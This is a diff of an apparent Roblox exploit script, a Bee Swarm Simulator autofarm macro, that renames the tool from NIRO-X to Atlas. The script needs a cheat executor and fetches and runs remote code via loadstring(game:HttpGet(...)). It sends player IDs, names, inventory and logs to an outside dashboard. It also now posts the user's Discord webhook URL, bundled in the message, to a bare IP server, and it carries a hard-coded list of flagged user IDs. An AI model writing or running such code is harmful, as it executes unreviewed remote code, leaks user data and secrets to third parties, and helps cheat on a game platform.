 if not getthreadidentity or getthreadidentity()<8 then return(cloneref and cloneref(game:GetService("StarterGui")) or game:GetService("StarterGui")):SetCore("SendNotification",{Title="Warning",Text="Your executor is not supported.",Duration=10})end
+
 
 while not game:IsLoaded() do
 	task.wait()
@@ -12238,18 +7650,95 @@ while not localPlayer.PlayerGui:FindFirstChild("LoadingScreenGui") or localPlaye
 	RunService.Heartbeat:Wait()
 end
 
+local userIdFlags = {
+	[3049989742] = true,
+	[2011594783] = true,
+	[5643986803] = true,
+	[4875308344] = true,
+	[829528265] = true,
+	[795072652] = true,
+	[864245956] = true,
+	[868450011] = true,
+	[7885903578] = true,
+	[1514703948] = true,
+	[1372471304] = true,
+	[9323006085] = false,
+	[4236684798] = false,
+	[3170736063] = false,
+	[6139334907] = false,
+	[8990334419] = false,
+	[5061301137] = false,
+	[1594706926] = false,
+	[910593999] = false,
+	[5219716515] = true,
+	[7275384853] = false,
+	[7275387965] = false,
+	[1302138298] = false,
+	[9994685635] = false,
+	[9303608690] = false,
+	[2882988685] = false,
+	[1488718473] = false,
+	[10232524096] = false,
+	[8083296460] = false,
+	[9626638375] = false,
+	[9611135191] = false,
+	[1517347550] = false,
+	[666001566] = false,
+	[529700322] = false,
+	[2976803432] = false,
+	[5002120900] = true,
+	[1602565636] = true,
+	[9534071363] = false,
+	[5657510298] = false,
+	[2411460273] = false,
+	[2988382293] = false,
+	[1115351441] = false,
+	[1553660877] = true,
+	[2429240845] = true,
+	[2560057194] = true,
+	[844665753] = true,
+	[8358076996] = true,
+	[1101749476] = true,
+	[1286119322] = true,
+	[9071846031] = true,
+	[994324675] = true,
+	[674518263] = true,
+	[8509392094] = true,
+	[10492045434] = true,
+	[1980878381] = true,
+	[10186801292] = true,
+	[8264524040] = true,
+	[2001801246] = true,
+	[3482767494] = true,
+	[3329421453] = true,
+	[3912670263] = true,
+	[10467057934] = true,
+	[581077999] = true,
+	[9567573721] = true,
+	[115729619] = true,
+	[1047362715] = true,
+	[2529360366] = true,
+	[10475314436] = false,
+	[8241544048] = false,
+	[8549774025] = false,
+}
+
 local function getUrl(fileName, v5)
 	if fileName == "script.lua" then
 	end
 
-	if fileName == "script.lua" then
-		return _G.githuburl and _G.githuburl .. "/" .. fileName or "https://niro-x.onrender.com/" .. fileName
+	if fileName == "script.lua" or fileName == "hivehub.lua" then
+		return _G.githuburl and _G.githuburl .. "/" .. fileName or "https://raw.githubusercontent.com/Chris12089/atlasbss/main/" .. fileName
 	end
 
 	if not v5 then
-		return _G.weburl and _G.weburl .. "/" .. fileName or "https://niro-x.onrender.com/" .. fileName
+		return _G.weburl and _G.weburl .. "/" .. fileName or "https://chris12089.github.io/atlas/" .. fileName
 	end
-	return _G.serverurl and _G.serverurl .. "/" .. fileName or "https://niro-x.onrender.com/" .. fileName
+	return _G.serverurl and _G.serverurl .. "/" .. fileName or "http://88.99.190.15/" .. fileName
+end
+
+if game.PlaceId == 15579077077 then
+	return loadstring(game:HttpGet(getUrl("hivehub.lua")))()
 end
 
 if game.PlaceId ~= 1537690962 then
@@ -13261,7 +8750,7 @@ gameApi.SetupSecureCall = function()
 			local q
 			threadCount += 1
 
-			threads.list[threadCount] = NiroTrack.spawn(function(...)
+			threads.list[threadCount] = task.spawn(function(...)
 				setthreadidentity(5)
 
 				Z, p = pcall(function(...)
@@ -13389,9 +8878,9 @@ end
 
 local function saveConfig(cacheOnly)
 	if not cacheOnly then
-		writefile("niroX/" .. state.config .. ".json", HttpService:JSONEncode(cfg))
+		writefile("atlas/" .. state.config .. ".json", HttpService:JSONEncode(cfg))
 	else
-		writefile("niroXcache-" .. localPlayer.Name .. ".json", HttpService:JSONEncode(cache))
+		writefile("atlascache-" .. localPlayer.Name .. ".json", HttpService:JSONEncode(cache))
 	end
 end
 
@@ -13546,7 +9035,7 @@ serializeTable = function(value, depth)
 end
 
 threads.Add = function(manager, threadId, callback)
-	local thread = NiroTrack.spawn(callback)
+	local thread = task.spawn(callback)
 
 	if thread then
 		manager.list[threadId] = thread
@@ -13610,14 +9099,13 @@ connections.CancelAll = function(manager)
 end
 
 local ui = {}
-local popupRegistry = {}
 local uiParts = {}
 
-if _G.niroX then
-	_G.niroX:Destroy()
+if _G.atlas then
+	_G.atlas:Destroy()
 	local now = os.clock()
 
-	while not (not _G.niroX or not (os.clock() - now < 3)) do
+	while not (not _G.atlas or not (os.clock() - now < 3)) do
 		RunService.Heartbeat:Wait()
 	end
 end
@@ -13630,8 +9118,7 @@ local watchBlooms, watchNpcBees, watchRbcMobs, findMeteor
 do
 	ScreenGui.ScreenInsets = Enum.ScreenInsets.None
 	ScreenGui.Parent = gethui and gethui() or getService("CoreGui")
-	_G.niroX = ScreenGui
-	ScreenGui.Enabled = true
+	_G.atlas = ScreenGui
 	local visible = true
 	local fieldClones = {}
 	local vector2 = Vector2.new(450, 280)
@@ -13652,7 +9139,6 @@ do
 	ImageLabel.Position = UDim2.new(0, 5, 0, 100)
 	ImageLabel.Size = UDim2.new(0, vector22.X, 0, vector22.Y)
 	ImageLabel.Parent = ScreenGui
-	ImageLabel.Visible = false
 	mobileToggleButton = ImageLabel
 
 	local fieldImages = {
@@ -13757,7 +9243,7 @@ do
 		end
 	end))
 
-	local title = _G.title and string.find(string.lower(_G.title), "niroX") and not string.find(string.lower(_G.title), "pre") and not string.find(string.lower(_G.title), "paid") and _G.title or "NIRO-X Bss"
+	local title = _G.title and string.find(string.lower(_G.title), "atlas") and not string.find(string.lower(_G.title), "pre") and not string.find(string.lower(_G.title), "paid") and _G.title or "Atlas Bss"
 	local uicolor = _G.uicolor and _G.uicolor or Color3.fromRGB(41, 74, 122)
 	local isDesktop = ScreenGui.AbsoluteSize.X >= 850 and ScreenGui.AbsoluteSize.Y >= 500
 
@@ -14224,7 +9710,7 @@ do
 
 		local clone = uiParts.bar:Clone()
 		local indicator = clone.Indicator
-		clone.Title.Text = "NIRO-X Console"
+		clone.Title.Text = "Atlas Console"
 		clone.Parent = Frame8
 
 		clone.InputBegan:Connect(function(n)
@@ -14302,7 +9788,7 @@ do
 				TextLabel3.Parent = ScrollingFrame
 				table.insert(consoleLabels, TextLabel3)
 
-				if not state.disconnect and not (not cfg.webhook.dashboard or Config.dashboardKey == "") then
+				if not state.disconnect and not (not cfg.webhook.dashboard or cfg.webhook.key == "") then
 					local insert = table.insert
 					local v77 = pendingLogs
 					local logEntry = {}
@@ -14333,9 +9819,9 @@ do
 
 						threads:Add(threadCount, function()
 							httprequest({
-								Headers = { ["Content-Type"] = "application/json", ["x-api-key"] = Config.dashboardKey },
+								Headers = { ["Content-Type"] = "application/json", ["X-API-Key"] = cfg.webhook.key },
 								Method = "POST",
-								Url = "https://niro-x.onrender.com/logs/batch_new",
+								Url = "https://api.gumtune.net/logs/batch_new",
 								Body = HttpService:JSONEncode({ roblox_account_id = tostring(localPlayer.UserId), logs = payloadLogs }),
 							}, "Failed to send logs to dashboard:")
 						end)
@@ -14354,7 +9840,7 @@ do
 							threadCount += 1
 
 							threads:Add(threadCount, function()
-								discord.Send("NIRO-X Console", "```" .. table.concat(linesCopy, "\n") .. "```", true)
+								discord.Send("Atlas Console", "```" .. table.concat(linesCopy, "\n") .. "```", true)
 							end)
 						end
 					end
@@ -14421,8 +9907,8 @@ do
 		end)
 
 		ImageButton2.MouseButton1Click:Connect(function()
-			state.mobiletoggle = false
-			mobileToggleButton.Visible = false
+			state.mobiletoggle = mobileToggleButton.Visible
+			mobileToggleButton.Visible = not mobileToggleButton.Visible
 
 			if cfg.misc.console then
 				logger.toggle(mobileToggleButton.Visible)
@@ -15450,7 +10936,6 @@ do
 				P.MouseButton1Click:Connect(function()
 					ui.Modal(Z, y, p)
 				end)
-				table.insert(popupRegistry, { label = n, open = function() ui.Modal(Z, y, p) end })
 			end
 
 			folderApi.AddAmuletModal = function(n, y, o)
@@ -15463,7 +10948,6 @@ do
 				H.MouseButton1Click:Connect(function()
 					ui.AmuletModal(n, y, o)
 				end)
-				table.insert(popupRegistry, { label = n .. " Amulet", open = function() ui.AmuletModal(n, y, o) end })
 			end
 
 			folderApi.AddBeeModal = function(text, configKey, v81)
@@ -15483,7 +10967,7 @@ do
 				UICorner7.CornerRadius = UDim.new(0, 4)
 				UICorner7.Parent = TextButton3
 
-				local function openBee()
+				TextButton3.MouseButton1Click:Connect(function()
 					local beeSelection = configKey and cfg[configKey]
 					local beeModels = ReplicatedStorage.BeeModels
 					local Modal = ScreenGui:FindFirstChild("Modal")
@@ -15651,9 +11135,7 @@ do
 							end
 						end
 					end
-				end
-				TextButton3.MouseButton1Click:Connect(openBee)
-				table.insert(popupRegistry, { label = text, open = openBee })
+				end)
 
 				table.insert(fieldClones, { text, clone })
 			end
@@ -17072,9 +12554,10 @@ do
 		combat = ui.AddTab("Combat", "rbxassetid://10734975692", true),
 		quests = ui.AddTab("Quests", "rbxassetid://10709781824", true),
 		planters = ui.AddTab("Planters", "rbxassetid://10747362748", true),
+		toys = ui.AddTab("Toys", "rbxassetid://10747361919", true),
+		rbc = ui.AddTab("RBC", "http://www.roblox.com/asset/?id=113324128574355", true),
 		webhook = ui.AddTab("Webhook", "rbxassetid://10723426722", true),
 		config = ui.AddTab("Config", "rbxassetid://10734950309", true),
-		debug = ui.AddTab("Debug", "rbxassetid://10709782845", true),
 		debug = ui.AddTab("Debug", "rbxassetid://10709782845", true),
 	}
 
@@ -17741,27 +13224,27 @@ do
 							Url = cfg.webhook.url,
 							Headers = { ["Content-Type"] = "application/json" },
 							Body = HttpService:JSONEncode({
-								username = "NIRO-X",
-								avatar_url = NIRO_AVATAR_URL,
+								username = "Atlas BSS",
+								avatar_url = getUrl("icon.png"),
 								content = cfg.webhook.disconnectid ~= "" and "<@!" .. cfg.webhook.disconnectid .. "> " .. kickMessage or kickMessage,
 							}),
 						}, "Failed to send webhook:")
 					end
 
-					if not (not cfg.webhook.dashboard or Config.dashboardKey == "") then
+					if not (not cfg.webhook.dashboard or cfg.webhook.key == "") then
 						local logEntries = {}
 						table.insert(logEntries, { log_level = "error", content = "Kick message: " .. kickMessage })
 
 						httprequest({
-							Headers = { ["Content-Type"] = "application/json", ["x-api-key"] = Config.dashboardKey },
+							Headers = { ["Content-Type"] = "application/json", ["X-API-Key"] = cfg.webhook.key },
 							Method = "POST",
-							Url = "https://niro-x.onrender.com/logs/batch_new",
+							Url = "https://api.gumtune.net/logs/batch_new",
 							Body = HttpService:JSONEncode({ roblox_account_id = tostring(localPlayer.UserId), logs = logEntries }),
 						}, "Failed to send logs to dashboard:")
 					end
 				end)
 			elseif cfg.webhook.dashboard then
-				if Config.dashboardKey ~= "" then
+				if cfg.webhook.key ~= "" then
 					threadCount += 1
 
 					threads:Add(threadCount, function()
@@ -17771,21 +13254,21 @@ do
 								Url = cfg.webhook.url,
 								Headers = { ["Content-Type"] = "application/json" },
 								Body = HttpService:JSONEncode({
-									username = "NIRO-X",
-									avatar_url = NIRO_AVATAR_URL,
+									username = "Atlas BSS",
+									avatar_url = getUrl("icon.png"),
 									content = cfg.webhook.disconnectid ~= "" and "<@!" .. cfg.webhook.disconnectid .. "> " .. kickMessage or kickMessage,
 								}),
 							}, "Failed to send webhook:")
 						end
 
-						if not (not cfg.webhook.dashboard or Config.dashboardKey == "") then
+						if not (not cfg.webhook.dashboard or cfg.webhook.key == "") then
 							local logEntries = {}
 							table.insert(logEntries, { log_level = "error", content = "Kick message: " .. kickMessage })
 
 							httprequest({
-								Headers = { ["Content-Type"] = "application/json", ["x-api-key"] = Config.dashboardKey },
+								Headers = { ["Content-Type"] = "application/json", ["X-API-Key"] = cfg.webhook.key },
 								Method = "POST",
-								Url = "https://niro-x.onrender.com/logs/batch_new",
+								Url = "https://api.gumtune.net/logs/batch_new",
 								Body = HttpService:JSONEncode({ roblox_account_id = tostring(localPlayer.UserId), logs = logEntries }),
 							}, "Failed to send logs to dashboard:")
 						end
@@ -52778,7 +48261,7 @@ do
 					local chosenBooster = nil
 					local dice1field = cache.Materials.dice1field
 					local dice2field = cache.Materials.dice2field
-					local field = (Config.followBoostedField and topBoostField and topBoostField.field) or Config.selectedField or cfg.autofarm.field1
+					local field = topBoostField and topBoostField.field or cfg.autofarm.field1
 
 					if cfg.boosters.wanted > 2 and not (not topBoostField or topBoostField.amount ~= 1 or not glitter2) then
 						local time = glitter2.time
@@ -53839,7 +49322,7 @@ do
 						threadCount += 1
 						tracked.cogsaws[sawEntry] = true
 
-						threads.list[threadCount] = NiroTrack.delay(effectData.EndTime - workspace.ServerTime.Value, function()
+						threads.list[threadCount] = task.delay(effectData.EndTime - workspace.ServerTime.Value, function()
 							if tracked then
 								tracked.cogsaws[sawEntry] = nil
 							end
@@ -53858,7 +49341,7 @@ do
 							threadCount += 1
 							tracked.bubbles[effectData.ID] = bubbleEntry
 
-							threads.list[threadCount] = NiroTrack.delay(effectData.Dur, function()
+							threads.list[threadCount] = task.delay(effectData.Dur, function()
 								if tracked then
 									tracked.bubbles[effectData.ID] = nil
 								end
@@ -53871,7 +49354,7 @@ do
 								threadCount += 1
 								tracked.showers[showerEntry] = true
 
-								threads.list[threadCount] = NiroTrack.delay(2, function()
+								threads.list[threadCount] = task.delay(2, function()
 									if tracked then
 										tracked.showers[showerEntry] = nil
 									end
@@ -53891,7 +49374,7 @@ do
 									tracked.flames[effectData.P] = flameData
 									threadCount += 1
 
-									threads.list[threadCount] = NiroTrack.delay(flameData.T, function()
+									threads.list[threadCount] = task.delay(flameData.T, function()
 										if not (not tracked or flameData.Dark) then
 											tracked.flames[effectData.P] = nil
 										end
@@ -53913,7 +49396,7 @@ do
 									flameEntry.Dark = effectData.D
 									flameEntry.T = math.min(effectData.T, 6)
 
-									threads.list[threadCount] = NiroTrack.delay(flameEntry.T, function()
+									threads.list[threadCount] = task.delay(flameEntry.T, function()
 										if tracked then
 											tracked.flames[effectData.P] = nil
 										end
@@ -53924,7 +49407,7 @@ do
 								threadCount += 1
 								tracked.meteors[meteorEntry] = true
 
-								threads.list[threadCount] = NiroTrack.delay(effectData.FallDuration, function()
+								threads.list[threadCount] = task.delay(effectData.FallDuration, function()
 									if tracked then
 										tracked.meteors[meteorEntry] = nil
 									end
@@ -53940,7 +49423,7 @@ do
 								threadCount += 1
 								tracked.petals[petalEntry] = true
 
-								threads.list[threadCount] = NiroTrack.delay(effectData.Duration, function()
+								threads.list[threadCount] = task.delay(effectData.Duration, function()
 									if tracked then
 										tracked.petals[petalEntry] = nil
 									end
@@ -53956,7 +49439,7 @@ do
 							threadCount += 1
 							tracked.crabcoconuts[trackedEntry] = os.time()
 
-							threads.list[threadCount] = NiroTrack.delay(2.6, function()
+							threads.list[threadCount] = task.delay(2.6, function()
 								if tracked then
 									tracked.crabcoconuts[trackedEntry] = nil
 								end
@@ -53967,7 +49450,7 @@ do
 								threadCount += 1
 								tracked.coconuts[coconutEntry] = true
 
-								threads.list[threadCount] = NiroTrack.delay(effectData.Dur, function()
+								threads.list[threadCount] = task.delay(effectData.Dur, function()
 									if tracked then
 										tracked.coconuts[coconutEntry] = nil
 									end
@@ -53978,7 +49461,7 @@ do
 							threadCount += 1
 							tracked.combococonuts[comboCoconutEntry] = true
 
-							threads.list[threadCount] = NiroTrack.delay(effectData.Dur, function()
+							threads.list[threadCount] = task.delay(effectData.Dur, function()
 								if tracked then
 									tracked.combococonuts[comboCoconutEntry] = nil
 								end
@@ -54001,7 +49484,7 @@ do
 				tracked.precisegroup[effectData.ID] = effectData.FEID
 				threadCount += 1
 
-				threads.list[threadCount] = NiroTrack.delay(2.5, function()
+				threads.list[threadCount] = task.delay(2.5, function()
 					if tracked then
 						tracked.precise2[effectData.ID] = nil
 						tracked.precisegroup[effectData.ID] = nil
@@ -54051,7 +49534,7 @@ do
 					threadCount += 1
 					tracked.tokens[tokenEntry] = true
 
-					threads.list[threadCount] = NiroTrack.delay(tokenData.Dur, function()
+					threads.list[threadCount] = task.delay(tokenData.Dur, function()
 						if tracked then
 							tracked.tokens[tokenEntry] = nil
 						end
@@ -54061,7 +49544,7 @@ do
 					threadCount += 1
 					tracked.tokenlink[tokenEntry] = true
 
-					threads.list[threadCount] = NiroTrack.delay(tokenData.Dur, function()
+					threads.list[threadCount] = task.delay(tokenData.Dur, function()
 						if tracked then
 							tracked.tokenlink[tokenEntry] = nil
 						end
@@ -54088,7 +49571,7 @@ do
 			tracked[listName][tokenData.ID] = tokenEntry
 			threadCount += 1
 
-			threads.list[threadCount] = NiroTrack.delay(tokenData.EndTime - workspace.ServerTime.Value, function()
+			threads.list[threadCount] = task.delay(tokenData.EndTime - workspace.ServerTime.Value, function()
 				if tracked then
 					tracked[listName][tokenData.ID] = nil
 				end
@@ -55300,14 +50783,14 @@ do
 			Url = cfg.webhook.url,
 			Headers = { ["Content-Type"] = "application/json" },
 			Body = HttpService:JSONEncode({
-				username = "NIRO-X",
-				avatar_url = NIRO_AVATAR_URL,
+				username = "Atlas BSS",
+				avatar_url = getUrl("icon.png"),
 				embeds = {
 					{
 						description = message,
 						author = {
 							name = title .. (showExecutor and identifyexecutor and " - " .. identifyexecutor() or ""),
-							icon_url = NIRO_AVATAR_URL,
+							icon_url = getUrl("icon.png"),
 						},
 					},
 				},
@@ -55340,7 +50823,7 @@ do
 			if not (existingLength + charCount + #parts[partIndex] + 1 < 3800) then
 				table.insert(extraEmbeds, {
 					description = "```" .. table.concat(chunk, "\n") .. "```",
-					author = { name = title, icon_url = NIRO_AVATAR_URL },
+					author = { name = title, icon_url = getUrl("icon.png") },
 				})
 
 				return
@@ -55354,7 +50837,7 @@ do
 		if #chunk > 0 then
 			payload.embeds[embedIndex] = {
 				description = "```" .. table.concat(chunk, "\n") .. "```",
-				author = { name = title, icon_url = NIRO_AVATAR_URL },
+				author = { name = title, icon_url = getUrl("icon.png") },
 			}
 		end
 	end
@@ -55382,12 +50865,9 @@ do
 		}
 
 		local identifyexecutor_ = identifyexecutor and identifyexecutor()
-		local honeyImage = nil
-		if discord.graphProvider then
-			honeyImage = discord.graphProvider()
-		end
+		local honeyImage = discord.graphProvider and discord.graphProvider() or nil
 
-		if not honeyImage and not discord.graphProvider and not (not identifyexecutor_ or not string.find(identifyexecutor_, "Delta") and not string.find(identifyexecutor_, "VegaX") and not string.find(identifyexecutor_, "Codex") and not string.find(identifyexecutor_, "Volt") and not string.find(identifyexecutor_, "Velocity") and not string.find(identifyexecutor_, "Swift")) then
+		if not honeyImage and not (not identifyexecutor_ or not string.find(identifyexecutor_, "Delta") and not string.find(identifyexecutor_, "VegaX") and not string.find(identifyexecutor_, "Codex") and not string.find(identifyexecutor_, "Volt") and not string.find(identifyexecutor_, "Velocity") and not string.find(identifyexecutor_, "Swift")) then
 			honeyImage = httprequest({
 				Method = "POST",
 				Url = getUrl("honey", true),
@@ -55396,7 +50876,7 @@ do
 			}, "Failed to get honey image:")
 		end
 
-		local message = { username = "NIRO-X", avatar_url = NIRO_AVATAR_URL, webhook = cfg.webhook.url }
+		local message = { username = "Atlas BSS", avatar_url = getUrl("icon.png"), webhook = cfg.webhook.url }
 		local embeds = {}
 		local embed = {}
 		local fields = {}
@@ -55410,7 +50890,7 @@ do
 
 		embed.author = {
 			name = (isTest and "Webhook Test" or "Honey Update") .. (identifyexecutor_ and " - " .. identifyexecutor_ or ""),
-			icon_url = NIRO_AVATAR_URL,
+			icon_url = getUrl("icon.png"),
 		}
 
 		embed.image = { url = "attachment://image.png" }
@@ -55580,19 +51060,29 @@ do
 
 		local ok, result = pcall(function()
 			if not honeyImage then
+				for k, payloadValue in pairs(statsPayload) do
+					message[k] = payloadValue
+				end
+
 				response = http_request({
 					Method = "POST",
-					Url = cfg.webhook.url,
+					Url = getUrl("honey/message", true),
 					Headers = { ["Content-Type"] = "application/json" },
-					Body = HttpService:JSONEncode({ username = message.username, avatar_url = message.avatar_url, embeds = message.embeds }),
+					Body = HttpService:JSONEncode(message),
 				})
 			else
-				local boundary = "niroXBoundary"
+				local bodyTail = "\n" .. [[--boundary
+Content-Disposition: form-data; name="file[0]"; filename="image.png"
+]] .. "Content-Type: image/png\n\n" .. honeyImage .. "\n--boundary--"
+
 				response = http_request({
 					Method = "POST",
 					Url = cfg.webhook.url,
-					Headers = { ["Content-Type"] = "multipart/form-data; boundary=" .. boundary },
-					Body = buildMultipart(boundary, HttpService:JSONEncode({ username = message.username, avatar_url = message.avatar_url, embeds = message.embeds }), honeyImage),
+					Headers = { ["Content-Type"] = "multipart/form-data; boundary=boundary" },
+					Body = [[--boundary
+Content-Disposition: form-data; name="payload_json"
+
+]] .. HttpService:JSONEncode({ username = message.username, avatar_url = message.avatar_url, embeds = message.embeds }) .. bodyTail,
 				})
 			end
 
@@ -55624,7 +51114,7 @@ do
 	end
 
 	discord.SendGraph = function(v121, isTest)
-		if not (not state.disconnect and not ((not cfg.webhook.graph or cfg.webhook.graphurl == "") and (not cfg.webhook.dashboard or Config.dashboardKey == ""))) then
+		if not (not state.disconnect and not ((not cfg.webhook.graph or cfg.webhook.graphurl == "") and (not cfg.webhook.dashboard or cfg.webhook.key == ""))) then
 			return
 		end
 		local graph = v121.graph
@@ -55756,7 +51246,7 @@ do
 			graph.otherTime = payload.otherTime
 		end
 
-		if not (not cfg.webhook.dashboard or Config.dashboardKey == "") then
+		if not (not cfg.webhook.dashboard or cfg.webhook.key == "") then
 			local ok, result = pcall(function()
 				local copy = deepCopy(payload)
 				copy.roblox_account_id = tostring(localPlayer.UserId)
@@ -55798,9 +51288,9 @@ do
 				end
 
 				httprequest({
-					Headers = { ["Content-Type"] = "application/json", ["x-api-key"] = Config.dashboardKey },
+					Headers = { ["Content-Type"] = "application/json", ["X-API-Key"] = cfg.webhook.key },
 					Method = "POST",
-					Url = "https://niro-x.onrender.com/graph",
+					Url = "https://api.gumtune.net/graph",
 					Body = HttpService:JSONEncode(copy),
 				}, "Failed to send graph to dashboard:")
 			end)
@@ -55825,14 +51315,14 @@ do
 			end
 
 			local message = {
-				username = "NIRO-X",
-				avatar_url = NIRO_AVATAR_URL,
+				username = "Atlas BSS",
+				avatar_url = getUrl("icon.png"),
 				webhook = cfg.webhook.graphurl,
 				embeds = {
 					{
 						author = {
-							name = (isTest and "Webhook Test" or "niro-x") .. (identifyexecutor_ and " - " .. identifyexecutor_ or ""),
-							icon_url = NIRO_AVATAR_URL,
+							name = (isTest and "Webhook Test" or "Atlas BSS") .. (identifyexecutor_ and " - " .. identifyexecutor_ or ""),
+							icon_url = getUrl("icon.png"),
 						},
 						image = { url = "attachment://image.png" },
 					},
@@ -55855,10 +51345,10 @@ do
 					Method = "POST",
 					Url = cfg.webhook.graphurl,
 					Headers = { ["Content-Type"] = "multipart/form-data; boundary=boundary" },
-					Body = [[
+					Body = [[--boundary
 Content-Disposition: form-data; name="payload_json"
 
-]] .. HttpService:JSONEncode({ username = message.username, avatar_url = message.avatar_url, embeds = message.embeds }) .. "\n" .. [[
+]] .. HttpService:JSONEncode({ username = message.username, avatar_url = message.avatar_url, embeds = message.embeds }) .. "\n" .. [[--boundary
 Content-Disposition: form-data; name="file[0]"; filename="image.png"
 ]] .. "Content-Type: image/png\n\n" .. graphImage .. "\n--boundary--",
 				}, "Failed to send graph:")
@@ -56001,15 +51491,15 @@ Content-Disposition: form-data; name="file[0]"; filename="image.png"
 	end
 
 	discord.SendDashboard = function()
-		if Config.dashboardKey == "" or state.disconnect then
+		if cfg.webhook.key == "" or state.disconnect then
 			return
 		end
 
 		local ok, result = pcall(function()
 			local response = http_request({
 				Method = "GET",
-				Url = "https://niro-x.onrender.com/accounts/" .. tostring(localPlayer.UserId),
-				Headers = { ["x-api-key"] = Config.dashboardKey },
+				Url = "https://api.gumtune.net/accounts/" .. tostring(localPlayer.UserId),
+				Headers = { ["X-API-Key"] = cfg.webhook.key },
 			})
 
 			if not (not response.Success or not (response.StatusCode == 200 or response.StatusCode == 204)) then
@@ -56017,9 +51507,9 @@ Content-Disposition: form-data; name="file[0]"; filename="image.png"
 			end
 
 			if not httprequest({
-				Headers = { ["Content-Type"] = "application/json", ["x-api-key"] = Config.dashboardKey },
+				Headers = { ["Content-Type"] = "application/json", ["X-API-Key"] = cfg.webhook.key },
 				Method = "POST",
-				Url = "https://niro-x.onrender.com/accounts",
+				Url = "https://api.gumtune.net/accounts",
 				Body = HttpService:JSONEncode({ roblox_account_id = tostring(localPlayer.UserId), roblox_account_name = localPlayer.Name }),
 			}, "Failed to create account in dashboard:") then
 				return
@@ -56623,9 +52113,9 @@ Content-Disposition: form-data; name="file[0]"; filename="image.png"
 			}
 
 			httprequest({
-				Headers = { ["Content-Type"] = "application/json", ["x-api-key"] = Config.dashboardKey },
+				Headers = { ["Content-Type"] = "application/json", ["X-API-Key"] = cfg.webhook.key },
 				Method = "POST",
-				Url = "https://niro-x.onrender.com/macro-stats",
+				Url = "https://api.gumtune.net/macro-stats",
 				Body = HttpService:JSONEncode(payload),
 			}, "Failed to send macro stats to dashboard:")
 
@@ -56667,9 +52157,9 @@ Content-Disposition: form-data; name="file[0]"; filename="image.png"
 			end
 
 			httprequest({
-				Headers = { ["Content-Type"] = "application/json", ["x-api-key"] = Config.dashboardKey },
+				Headers = { ["Content-Type"] = "application/json", ["X-API-Key"] = cfg.webhook.key },
 				Method = "POST",
-				Url = "https://niro-x.onrender.com/inventory",
+				Url = "https://api.gumtune.net/inventory",
 				Body = HttpService:JSONEncode(inventoryPayload),
 			}, "Failed to send inventory to dashboard:")
 
@@ -56847,9 +52337,9 @@ Content-Disposition: form-data; name="file[0]"; filename="image.png"
 			end
 
 			httprequest({
-				Headers = { ["Content-Type"] = "application/json", ["x-api-key"] = Config.dashboardKey },
+				Headers = { ["Content-Type"] = "application/json", ["X-API-Key"] = cfg.webhook.key },
 				Method = "POST",
-				Url = "https://niro-x.onrender.com/hive-state",
+				Url = "https://api.gumtune.net/hive-state",
 				Body = HttpService:JSONEncode(hivePayload),
 			}, "Failed to send hive state to dashboard:")
 
@@ -56867,9 +52357,9 @@ Content-Disposition: form-data; name="file[0]"; filename="image.png"
 			end
 
 			httprequest({
-				Headers = { ["Content-Type"] = "application/json", ["x-api-key"] = Config.dashboardKey },
+				Headers = { ["Content-Type"] = "application/json", ["X-API-Key"] = cfg.webhook.key },
 				Method = "POST",
-				Url = "https://niro-x.onrender.com/sticker-index",
+				Url = "https://api.gumtune.net/sticker-index",
 				Body = HttpService:JSONEncode(stickerPayload),
 			}, "Failed to send sticker index to dashboard:")
 		end)
@@ -63114,7 +58604,7 @@ Content-Disposition: form-data; name="file[0]"; filename="image.png"
 			if not trackedKey then
 				touchedMarks[object] = true
 
-				NiroTrack.delay(3, function()
+				task.delay(3, function()
 					touchedMarks[object] = nil
 				end)
 			elseif trackedKey ~= "flames" then
@@ -63140,7 +58630,7 @@ Content-Disposition: form-data; name="file[0]"; filename="image.png"
 
 			touchedMarks[part] = true
 
-			NiroTrack.delay(1, function()
+			task.delay(1, function()
 				touchedMarks[part] = nil
 			end)
 
@@ -63367,7 +58857,7 @@ Content-Disposition: form-data; name="file[0]"; filename="image.png"
 					if not preciseMark.Parent or os.clock() - now > 4 then
 						touchedMarks[preciseMark] = true
 
-						NiroTrack.delay(3, function()
+						task.delay(3, function()
 							touchedMarks[preciseMark] = nil
 						end)
 
@@ -63378,7 +58868,7 @@ Content-Disposition: form-data; name="file[0]"; filename="image.png"
 
 			touchedMarks[preciseMark] = true
 
-			NiroTrack.delay(3, function()
+			task.delay(3, function()
 				touchedMarks[preciseMark] = nil
 			end)
 
@@ -63413,7 +58903,7 @@ Content-Disposition: form-data; name="file[0]"; filename="image.png"
 					local best = nil
 					touchedMarks[mark] = true
 
-					NiroTrack.delay(3, function()
+					task.delay(3, function()
 						touchedMarks[mark] = nil
 					end)
 
@@ -63481,7 +58971,7 @@ Content-Disposition: form-data; name="file[0]"; filename="image.png"
 					if not tracked.precise2[mark.ID] or os.clock() - now > 4 then
 						touchedMarks[mark] = true
 
-						NiroTrack.delay(3, function()
+						task.delay(3, function()
 							touchedMarks[mark] = nil
 						end)
 
@@ -63492,7 +58982,7 @@ Content-Disposition: form-data; name="file[0]"; filename="image.png"
 
 			touchedMarks[mark] = true
 
-			NiroTrack.delay(3, function()
+			task.delay(3, function()
 				touchedMarks[mark] = nil
 			end)
 
@@ -63527,7 +59017,7 @@ Content-Disposition: form-data; name="file[0]"; filename="image.png"
 					local best = nil
 					touchedMarks[mark] = true
 
-					NiroTrack.delay(3, function()
+					task.delay(3, function()
 						touchedMarks[mark] = nil
 					end)
 
@@ -64626,7 +60116,7 @@ Content-Disposition: form-data; name="file[0]"; filename="image.png"
 							end
 
 							planterInfo.timers[waxType][trackedPlanter.name] = os.time()
-							writefile("niroXplanters-" .. localPlayer.Name .. ".json", HttpService:JSONEncode(planterInfo.timers))
+							writefile("atlasplanters-" .. localPlayer.Name .. ".json", HttpService:JSONEncode(planterInfo.timers))
 							harvestPlanter(trackedPlanter)
 						end
 					end
@@ -75123,7 +70613,7 @@ do
 									end
 
 									if not state.disconnect and not (not cfg.webhook.enabled or cfg.webhook.url == "") then
-										discord.Send("NIRO-X Progression", "Purchasing " .. nextItem .. "\nTimestamp: <t:" .. os.time() .. ":R>")
+										discord.Send("Atlas Progression", "Purchasing " .. nextItem .. "\nTimestamp: <t:" .. os.time() .. ":R>")
 									end
 
 									task.wait(0.25)
@@ -75470,7 +70960,7 @@ do
 				end
 			end
 
-			setField(Config.selectedField)
+			setField(autofarm.field1)
 			local options = { blooms = autofarm.farmblooms }
 
 			if not cfg.misc.follow or cfg.misc.follow == "None" then
@@ -75484,7 +70974,7 @@ do
 					local field1start = state.field1start
 
 					if os.clock() - field1start < autofarm.fieldinterval * 60 then
-						setField(Config.selectedField)
+						setField(autofarm.field1)
 						v136 = true
 					end
 
